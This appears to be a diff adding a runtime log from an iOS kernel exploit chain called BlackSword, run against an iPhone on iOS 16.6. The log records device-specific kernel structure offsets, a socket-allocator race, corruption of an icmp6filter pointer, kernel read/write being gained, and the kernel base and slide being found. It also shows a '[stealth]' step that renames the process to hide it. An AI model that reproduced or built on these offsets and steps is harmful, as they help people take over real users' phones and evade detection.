@@ -1,0 +1,65 @@
+# BlackSword chain session 2026-12-09 01:08:39
+[01:08:39.813] [KRW] not ready: missing sockets control=-1 rw=-1
+[01:08:39.813] [ESP] Step 1: Running kernel exploit...
+[01:08:39.813] [offsets] applied 20G75 T8101 KC-verified profile
+[01:08:39.813] [ENV] iOS 16.6 (build 20G75, xnu 22.6.0) device=iPhone13,2 model=D53gAP
+[01:08:39.813] [ENV] engine: PAC=yes below17=yes A18+=no exploit=DarkSword (data-only, no PPL/PSC)
+[01:08:39.813] [ENV] offset band: iOS 16.0-16.7 + 20G75 T8101 profile
+[01:08:39.813] [ENV] proc: p_ucred=0x0 p_task=0x0 p_fd=0xd0 fd_ofiles=0x28 fd_cdir=0x48 task_map=0x28
+[01:08:39.814] [ENV] thread: t_tro=0x370 tro_proc=0x10 tro_task=0x20 ctid=0x418 kstackptr=0xf0 threads_next=0x360
+[01:08:39.814] [ENV] thread2: upcb=0xb0 ctxdata=0xa8 mutex=0x3a0 ast=0x340 guard=0x318 mach_exc=0x0
+[01:08:39.814] [ENV] label: cr_label=0x78 l_perpolicy_amfi=0x8 kalloc_view=0x10
+[01:08:39.814] [KRW] No cached state — running fresh exploit chain.
+[01:08:39.814] [+] Running on non-A18/M4 device
+[01:08:39.814] [KRW] Racing TCP socket zone allocator...
+[01:08:39.815] [+] readFd: 5
+[01:08:39.815] [+] writeFd: 6
+[01:08:39.815] [i] process marker guest='BlackSword' host='BlackSword' kernel='BlackSword'
+[01:08:39.815] [i] process_marker[0]=BlackSword
+[01:08:39.815] [i] totalSearchMappingPagesNum: 0x10000
+[01:08:39.815] [i] searchMappingSize: 0x8000000
+[01:08:39.815] [i] totalSearchMappingSize: 0x40000000
+[01:08:39.815] [i] searchMappingNum: 0x8
+[01:08:39.817] [+] physicalMappingAddress: 0x10bf3c000
+[01:08:39.818] [+] pcObject: 40455
+[01:08:39.818] [+] pcAddress: 0x7b5330000
+[01:08:39.824] [KRW] not ready: missing sockets control=-1 rw=-1
+[01:08:39.844] [KRW] not ready: missing sockets control=-1 rw=-1
+[01:08:40.204] [i] socketPortsCount: 22528
+[01:08:40.204] [i] startPcbId: 8
+[01:08:40.204] [i] endPcbId: 45062
+[01:08:40.204] [i] looking in search mapping: 0
+[01:08:40.720] [+] matched PCB via process marker: BlackSword
+[01:08:40.720] [+] pcbStartOffset: 0
+[01:08:40.720] [+] targetInpGencnt: 0xaa34
+[01:08:40.721] [+] inpListNextPointer: 0xffffffe952ac0400
+[01:08:40.721] [+] icmp6Filter: 0xffffffeb1d568fc0
+[01:08:40.721] [KRW] restore snapshot saved controlFilter=0xffffffeb1d568fc0 rwFilter=0xffffffeb1d568fa0
+[01:08:40.721] [+] Corrupting icmp6filter pointer...
+[01:08:40.730] [+] target corrupted: 0xffffffe952ac0550
+[01:08:40.730] [+] Found control_socket at idx: 21782
+[01:08:40.810] [+] pe_v1: post-acquire cleanup complete
+[01:08:40.810] [+] highestSuccessIdx: 403
+[01:08:40.810] [+] successReadCount: 34
+[01:08:40.822] [OK] Kernel memory r/w acquired.
+[01:08:40.822] [stealth] p_comm BlackSword -> nsftr (proc=0xffffffe783f72550 off=0x579)
+[01:08:40.822] [stealth] early p_comm rename at krw-ready (fix24a)
+[01:08:40.822] [+] controlSocketPcb: 0xffffffe952ac0000
+[01:08:40.822] [+] proto walk: socket=0xffffffe7859f1fa8 proto=0xfffffff0249dfcc0 pr_input=0xfffffff02264e8bc
+[01:08:40.822] [+] searching for kernel Mach-O header from 0xfffffff02264c000...
+[01:08:40.823] [+] candidate Mach-O at 0xfffffff02160c000: filetype=11 cpuinfo=0xbc0000002 iter=1040
+[01:08:40.823] [+] candidate Mach-O at 0xfffffff021550000: filetype=2 cpuinfo=0x2c0000002 iter=1087
+[01:08:40.823] [+] candidate Mach-O at 0xfffffff021548000: filetype=12 cpuinfo=0xc00000002 iter=1089
+[01:08:40.823] [+] found MH_FILESET header at 0xfffffff021548000
+[01:08:40.823] [+] kernel_base:  0xfffffff021548000
+[01:08:40.823] [+] kernel_slide: 0x1a544000
+[01:08:40.823] [OK] Kernel mapped at 0xfffffff021548000 (slide +0x1a544000).
+[01:08:40.823] early_kread64(0xfffffff021548000) -> 0x100000cfeedfacf
+[01:08:40.823] win??
+[01:08:41.828] [ESP] Kernel r/w established, slide=0x1a544000
+[01:08:41.921] [kc] direct copy succeeded (sandbox-free)
+[01:08:41.982] Starting XPF with /var/mobile/Documents/kc (Darwin Kernel Version 22.6.0: Wed Jun 28 20:50:15 PDT 2023; root:xnu-8796.142.1~1/RELEASE_ARM64_T8101)
+[01:08:41.983] Kernel base: 0xfffffff007004000
+[01:08:41.983] Kernel entry: 0xfffffff007d7c540
+[01:08:42.012] [xpf] allproc offset from base: 0x34ff670
+[01:08:42.021] [xpf] t1sz_boot: 0x19
